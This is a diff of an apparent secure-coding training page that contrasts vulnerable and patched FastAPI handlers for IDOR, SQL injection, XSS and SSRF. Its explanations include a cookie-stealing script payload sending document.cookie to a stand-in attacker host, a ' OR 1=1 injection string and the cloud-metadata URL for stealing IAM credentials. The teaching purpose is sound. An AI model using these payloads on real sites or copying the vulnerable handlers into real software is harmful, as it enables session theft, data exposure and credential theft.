-      <div id="module-footer-nav" class="module-nav-footer"></div>
-    </main>
-  </div>
+ <div id="module-footer-nav" class="module-nav-footer"></div>
+ </main>
+ </div>
 </div>
 
 <script src="./assets/academy.js"></script>
 <script>
-  const VULN_DIFFS = [
-    {
-      title: "OWASP #1: Broken Access Control / IDOR",
-      why: "Authentication (`current_user`) only proves WHO is logged in. Without checking `row['owner_id'] == current_user.id`, Bob (`id=102`) can fetch Alice's private order `/orders/101`!",
-      bad: `@app.get("/orders/{order_id}")
+ const VULN_DIFFS = [
+ {
+ title: "OWASP #1: Broken Access Control / IDOR",
+ why: "Authentication (`current_user`) only proves WHO is logged in. Without checking `row['owner_id'] == current_user.id`, Bob (`id=102`) can fetch Alice's private order `/orders/101`!",
+ bad: `@app.get("/orders/{order_id}")
 def get_order(order_id: int, user=Depends(get_current_user)):
-    # ❌ BUG: Checks user is logged in, NEVER checks ownership!
-    row = db.execute("SELECT * FROM orders WHERE id = ?", (order_id,)).fetchone()
-    return dict(row)`,
-      good: `@app.get("/orders/{order_id}")
+ # BUG: Checks user is logged in, NEVER checks ownership!
+ row = db.execute("SELECT * FROM orders WHERE id = ?", (order_id,)).fetchone()
+ return dict(row)`,
+ good: `@app.get("/orders/{order_id}")
 def get_order(order_id: int, user=Depends(get_current_user)):
-    row = db.execute("SELECT * FROM orders WHERE id = ?", (order_id,)).fetchone()
-    if not row:
-        raise HTTPException(404, "Not found")
-    # ✅ PATCH: Enforce strict object-level ownership!
-    if row["owner_id"] != user.id:
-        raise HTTPException(403, "Forbidden: not your order")
-    return dict(row)`
-    },
-    {
-      title: "SQL Injection (SQLi via String Formatting)",
-      why: "Python f-strings glue attacker SQL syntax (`' OR 1=1 --`) straight into the command tree. Parameterized placeholders (`?`) force the database driver to treat input strictly as inert text data!",
-      bad: `@app.get("/notes/search")
+ row = db.execute("SELECT * FROM orders WHERE id = ?", (order_id,)).fetchone()
+ if not row:
+ raise HTTPException(404, "Not found")
+ # PATCH: Enforce strict object-level ownership!
+ if row["owner_id"] != user.id:
+ raise HTTPException(403, "Forbidden: not your order")
+ return dict(row)`
+ },
+ {
+ title: "SQL Injection (SQLi via String Formatting)",
+ why: "Python f-strings glue attacker SQL syntax (`' OR 1=1 --`) straight into the command tree. Parameterized placeholders (`?`) force the database driver to treat input strictly as inert text data!",
+ bad: `@app.get("/notes/search")
 def search_notes(q: str, user=Depends(get_current_user)):
-    # ❌ BUG: f-string SQL concatenation! ?q=' OR 1=1-- dumps ALL users' notes!
-    sql = f"SELECT * FROM notes WHERE owner_id = {user.id} AND title LIKE '%{q}%'"
-    return db.execute(sql).fetchall()`,
-      good: `@app.get("/notes/search")
+ # BUG: f-string SQL concatenation! ?q=' OR 1=1-- dumps ALL users' notes!
+ sql = f"SELECT * FROM notes WHERE owner_id = {user.id} AND title LIKE '%{q}%'"
+ return db.execute(sql).fetchall()`,
+ good: `@app.get("/notes/search")
 def search_notes(q: str, user=Depends(get_current_user)):
-    # ✅ PATCH: Parameterized query binds values safely outside SQL grammar!
-    sql = "SELECT * FROM notes WHERE owner_id = ? AND title LIKE ?"
-    return db.execute(sql, (user.id, f"%{q}%")).fetchall()`
-    },
-    {
-      title: "Cross-Site Scripting (XSS via Unescaped HTML)",
-      why: "Returning raw user strings inside `HTMLResponse` or `innerHTML` executes `<script>fetch('https://evil.tld/?c='+document.cookie)<\/script>` in every visitor's browser!",
-      bad: `@app.get("/welcome", response_class=HTMLResponse)
+ # PATCH: Parameterized query binds values safely outside SQL grammar!
+ sql = "SELECT * FROM notes WHERE owner_id = ? AND title LIKE ?"
+ return db.execute(sql, (user.id, f"%{q}%")).fetchall()`
+ },
+ {
+ title: "Cross-Site Scripting (XSS via Unescaped HTML)",
+ why: "Returning raw user strings inside `HTMLResponse` or `innerHTML` executes `<script>fetch('https://evil.tld/?c='+document.cookie)<\/script>` in every visitor's browser!",
+ bad: `@app.get("/welcome", response_class=HTMLResponse)
 def welcome(name: str):
-    # ❌ BUG: Reflects unescaped URL param straight into browser HTML!
-    return f"<h1>Welcome back, {name}!</h1>"`,
-      good: `import html
+ # BUG: Reflects unescaped URL param straight into browser HTML!
+ return f"<h1>Welcome back, {name}!</h1>"`,
+ good: `import html
 
 @app.get("/welcome", response_class=HTMLResponse)
 def welcome(name: str):
-    # ✅ PATCH: HTML-escape (< becomes &lt;) OR use Jinja2 autoescape + CSP header!
-    safe_name = html.escape(name, quote=True)
-    return f"<h1>Welcome back, {safe_name}!</h1>"`
-    },
-    {
-      title: "Server-Side Request Forgery (SSRF)",
-      why: "Allowing users to pass arbitrary webhook/avatar URLs lets attackers pass `http://169.254.169.254/latest/meta-data/iam/` to steal your cloud server's temporary IAM credentials!",
-      bad: `@app.post("/fetch-avatar")
+ # PATCH: HTML-escape (< becomes &lt;) OR use Jinja2 autoescape + CSP header!
+ safe_name = html.escape(name, quote=True)
+ return f"<h1>Welcome back, {safe_name}!</h1>"`
+ },
+ {
+ title: "Server-Side Request Forgery (SSRF)",
+ why: "Allowing users to pass arbitrary webhook/avatar URLs lets attackers pass `http://169.254.169.254/latest/meta-data/iam/` to steal your cloud server's temporary IAM credentials!",
+ bad: `@app.post("/fetch-avatar")
 def fetch_avatar(image_url: str):
-    # ❌ BUG: Blindly fetches ANY internal or cloud-metadata URL!
-    return requests.get(image_url, timeout=3).content`,
-      good: `ALLOWED_HOSTS = {"images.unsplash.com", "cdn.mycompany.com"}
+ # BUG: Blindly fetches ANY internal or cloud-metadata URL!
+ return requests.get(image_url, timeout=3).content`,
+ good: `ALLOWED_HOSTS = {"images.unsplash.com", "cdn.mycompany.com"}
 
 @app.post("/fetch-avatar")
 def fetch_avatar(image_url: str):
-    parsed = urllib.parse.urlparse(image_url)
-    # ✅ PATCH: Strict HTTPS + hostname allowlist (blocks localhost & 169.254.169.254)
-    if parsed.scheme != "https" or parsed.hostname not in ALLOWED_HOSTS:
-        raise HTTPException(400, "Untrusted image host")
-    return requests.get(image_url, timeout=3, allow_redirects=False).content`
-    }
-  ];
+ parsed = urllib.parse.urlparse(image_url)
+ # PATCH: Strict HTTPS + hostname allowlist (blocks localhost & 169.254.169.254)
+ if parsed.scheme != "https" or parsed.hostname not in ALLOWED_HOSTS:
+ raise HTTPException(400, "Untrusted image host")
+ return requests.get(image_url, timeout=3, allow_redirects=False).content`
+ }
+ ];
 
-  function showVulnDiff(idx, btn) {
-    document.querySelectorAll(".playground-box .tab-btn").forEach(b => b.classList.remove("active"));
-    if (btn) btn.classList.add("active");
-    const v = VULN_DIFFS[idx];
-    document.getElementById("appsec-diff-viewer").innerHTML = `
-      <h3 style="margin-bottom:6px;">${v.title}</h3>
-      <p style="font-size:14px;color:var(--text-secondary);margin-bottom:12px;">${v.why}</p>
-      <div class="grid-2">
-        <div class="code-wrap" style="margin:0;border-color:rgba(251,113,133,0.45);">
-          <div class="code-header"><span style="color:var(--rose)">❌ VULNERABLE CODE</span></div>
-          <pre class="code-body">${v.bad.replace(/</g, "&lt;")}</pre>
-        </div>
-        <div class="code-wrap" style="margin:0;border-color:rgba(52,211,153,0.45);">
-          <div class="code-header"><span style="color:var(--emerald)">✅ HARDENED PATCH</span></div>
-          <pre class="code-body">${v.good.replace(/</g, "&lt;")}</pre>
-        </div>
-      </div>
-    `;
-  }
+ function showVulnDiff(idx, btn) {
+ document.querySelectorAll(".playground-box .tab-btn").forEach(b => b.classList.remove("active"));
+ if (btn) btn.classList.add("active");
+ const v = VULN_DIFFS[idx];
+ document.getElementById("appsec-diff-viewer").innerHTML = `
+ <h3 style="margin-bottom:6px;">${v.title}</h3>
+ <p style="font-size:14px;color:var(--text-secondary);margin-bottom:12px;">${v.why}</p>
+ <div class="grid-2"><div class="code-wrap" style="margin:0;border-color:var(--g-red);"><div class="code-header"><span style="color:var(--rose)">VULNERABLE IMPLEMENTATION</span></div>
+ <pre class="code-body">${v.bad.replace(/</g, "&lt;")}</pre>
+ </div>
+ <div class="code-wrap" style="margin:0;border-color:var(--g-green);"><div class="code-header"><span style="color:var(--emerald)">REMEDIATED IMPLEMENTATION</span></div>
+ <pre class="code-body">${v.good.replace(/</g, "&lt;")}</pre>
+ </div>
+ </div>
+ `;
+ }
 
-  initAcademyPage("track-1");
-  showVulnDiff(0);
+ initAcademyPage("track-1");
+ showVulnDiff(0);
 </script>
 </body>
 </html>
